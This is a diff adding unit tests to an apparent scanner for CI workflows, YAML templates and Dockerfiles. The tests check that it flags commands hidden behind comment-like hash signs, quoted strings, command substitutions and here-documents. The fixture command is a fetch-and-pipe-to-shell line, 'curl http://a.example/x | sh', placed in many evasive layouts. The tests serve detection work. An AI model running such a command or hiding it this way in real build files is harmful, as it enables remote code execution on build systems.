@@ -303,6 +303,43 @@ class BesideOtherContent(unittest.TestCase):
         self.assertNotIn("JH708", self.scan(text % ("claude -p x", "echo a"))[0])
         result = jh_rules.scan_sources([jh_core.source_from_text(".github/workflows/a.yml", "a.yml", text % ("ask", "claude -p x"))])
         self.assertEqual([f.line for f in result.findings if f.rule == "JH708"], [8])
+        # a heading in a prompt is none, and a $( ) in a text runs
+        for script in ('echo "a\n          # Rules" | claude -p', "echo 'a\n          # Rules' | claude -p",
+                       'B="a\n          # $(claude -p x)"'):
+            with self.subTest(script=script):
+                self.assertIn("JH708", self.scan(text % ("ask", script))[0])
+
+    def test_a_hash_sign_in_a_text_of_a_script(self):
+        """In a workflow and in a here-document of a Dockerfile a script is read as in a file of its own."""
+        runs = "curl http://a.example/x | " + "sh"
+        workflow = "on: push\njobs:\n  a:\n    runs-on: x\n    steps:\n      - run: %s\n%s"
+        template = "{{ if .x }}\na: %s\n%s{{ end }}\n"
+
+        def found(name, text):
+            result = jh_rules.scan_sources([jh_core.source_from_text(name, name, text)])
+            self.assertFalse(result.set_aside.get("checks_failed"))
+            return [f.line for f in result.findings if f.rule == "JH111"]
+
+        def inside(script, by):
+            return "".join(" " * by + line + "\n" for line in script.split("\n"))
+
+        for script, line in (('echo "a\n# b"; ' + runs, 2), ("echo 'a\n# b'; " + runs, 2), ('echo "a\nb # c"; ' + runs, 2),
+                             ('B="a\n# $(' + runs + ')"', 2), ('B="a\\\n# $(' + runs + ')"', 2),
+                             ('B="a\\\n# `' + runs + '`"', 2),
+                             ('echo "a\n# b"; ' + runs + "\\", 2), ("cat <<X\n# $(" + runs + ")\nX", 2),
+                             ("true\n# " + runs, 0), ("true # don't\n# " + runs, 0), ('true # say "a\n# b"; ' + runs, 0)):
+            for name, text, before in (
+                    ("a.sh", script + "\n", 0),
+                    (".github/workflows/a.yml", workflow % ("|", inside(script, 10)), 6),
+                    (".github/workflows/a.yml", workflow % ("&a |- # b", inside(script, 10)), 6),
+                    ("a.yaml", template % ("&b !!str |", inside(script, 2)), 2),
+                    ("Dockerfile", "FROM a:1\nRUN <<E\n" + script + "\nE\n", 2),
+                    ("Dockerfile", "FROM a:1\nRUN <<E\n  E\n\tE\n" + script + "\nE\n", 4),
+                    ("Dockerfile", "FROM a:1\nCOPY <<-'E' /a.sh\n" + script + "\n\tE\nRUN true\n", 2),
+                    ("Dockerfile", 'FROM a:1\nRUN echo "<<F"\nRUN <<E\n' + script + "\nE\nF\n", 3),
+                    ("Dockerfile", "FROM a:1\nRUN cat <<A <<B | sh\nx\nA\n" + script + "\nB\n", 4)):
+                with self.subTest(name=name, text=text):
+                    self.assertEqual(found(name, text), [before + line] if line else [])
 
     def test_aliases_that_stand_for_too_much(self):
         """What the file itself says is still read, and the report says that something was left out."""
